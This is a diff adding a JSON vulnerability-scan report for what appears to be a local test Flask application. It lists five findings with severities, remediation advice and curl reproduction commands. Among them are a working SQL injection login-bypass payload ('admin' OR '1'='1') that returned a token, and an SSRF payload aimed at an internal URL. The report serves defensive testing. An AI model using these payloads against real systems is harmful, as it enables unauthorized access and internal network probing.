@@ -1,0 +1,97 @@
+[
+  {
+    "template-id": "sql-injection---authentication-bypass",
+    "info": {
+      "name": "SQL Injection - Authentication Bypass",
+      "severity": "critical",
+      "description": "The /login endpoint is vulnerable to SQL injection. Attacker can bypass authentication using SQL injection payloads in the username field.",
+      "remediation": "Use parameterized queries: cursor.execute('SELECT * FROM users WHERE name=? AND pass=?', (u, p))"
+    },
+    "type": "http",
+    "host": "http://127.0.0.1:8888",
+    "matched-at": "http://127.0.0.1:8888",
+    "extracted-results": [
+      "Payload: {'username': \"admin' OR '1'='1\", 'password': 'anything'}",
+      "Status: 200",
+      "Response: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4nIE9SICcxJz0nMSJ9.IGB0UZVxiN8SpO2RLTbGJ2SBxEfjbOZWzHySBV1Klm4"
+    ],
+    "curl-command": "curl -X POST http://127.0.0.1:8888/login -H 'Content-Type: application/json' -d '{\"username\": \"admin' OR '1'='1\", \"password\": \"anything\"}'",
+    "timestamp": "2025-12-19T23:17:16.933445Z"
+  },
+  {
+    "template-id": "server-side-request-forgery-(ssrf)",
+    "info": {
+      "name": "Server-Side Request Forgery (SSRF)",
+      "severity": "critical",
+      "description": "The /webhook endpoint is vulnerable to SSRF. Attacker can make the server send requests to arbitrary URLs including internal network resources and cloud metadata services.",
+      "remediation": "Implement URL allowlist and block internal IPs: ALLOWED_HOSTS = ['api.trusted.com']; if parsed.hostname not in ALLOWED_HOSTS: abort(403)"
+    },
+    "type": "http",
+    "host": "http://127.0.0.1:8888",
+    "matched-at": "http://127.0.0.1:8888",
+    "extracted-results": [
+      "Payload: {'url': 'http://127.0.0.1:8888/'}",
+      "Status: 200",
+      "Response length: 207 bytes",
+      "Response preview: <!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually please check your spelling and try agai"
+    ],
+    "curl-command": "curl -X POST http://127.0.0.1:8888/webhook -H 'Content-Type: application/json' -d '{\"url\": \"http://127.0.0.1:8888/\"}'",
+    "timestamp": "2025-12-19T23:17:16.961211Z"
+  },
+  {
+    "template-id": "missing-authentication",
+    "info": {
+      "name": "Missing Authentication",
+      "severity": "high",
+      "description": "Endpoint /avatar?file=test.png is accessible without authentication, allowing unauthorized access to sensitive functionality.",
+      "remediation": "Implement authentication decorator: @require_auth or use Flask-Login"
+    },
+    "type": "http",
+    "host": "http://127.0.0.1:8888",
+    "matched-at": "http://127.0.0.1:8888",
+    "extracted-results": [
+      "Endpoint: /avatar?file=test.png",
+      "Status: 500",
+      "No authentication required"
+    ],
+    "curl-command": "curl 'http://127.0.0.1:8888/avatar?file=test.png'",
+    "timestamp": "2025-12-19T23:17:16.968012Z"
+  },
+  {
+    "template-id": "missing-authentication",
+    "info": {
+      "name": "Missing Authentication",
+      "severity": "high",
+      "description": "Endpoint /webhook is accessible without authentication, allowing unauthorized access to sensitive functionality.",
+      "remediation": "Implement authentication decorator: @require_auth or use Flask-Login"
+    },
+    "type": "http",
+    "host": "http://127.0.0.1:8888",
+    "matched-at": "http://127.0.0.1:8888",
+    "extracted-results": [
+      "Endpoint: /webhook",
+      "Status: 200",
+      "No authentication required"
+    ],
+    "curl-command": "curl 'http://127.0.0.1:8888/webhook'",
+    "timestamp": "2025-12-19T23:17:16.976100Z"
+  },
+  {
+    "template-id": "information-disclosure---verbose-errors",
+    "info": {
+      "name": "Information Disclosure - Verbose Errors",
+      "severity": "medium",
+      "description": "Application returns verbose error messages that may reveal internal implementation details.",
+      "remediation": "Implement custom error handlers: @app.errorhandler(500); Use DEBUG=False in production"
+    },
+    "type": "http",
+    "host": "http://127.0.0.1:8888",
+    "matched-at": "http://127.0.0.1:8888",
+    "extracted-results": [
+      "Status: 500",
+      "Response: <!doctype html>\n<html lang=en>\n<title>500 Internal Server Error</title>\n<h1>Internal Server Error</h1>\n<p>The server encountered an internal error and was unable to complete your request. Either the server is overloaded or there is an error in the application.</p>\n"
+    ],
+    "curl-command": "curl -X POST http://127.0.0.1:8888/login -H 'Content-Type: application/json' -d '{}'",
+    "timestamp": "2025-12-19T23:17:16.979215Z"
+  }
+]
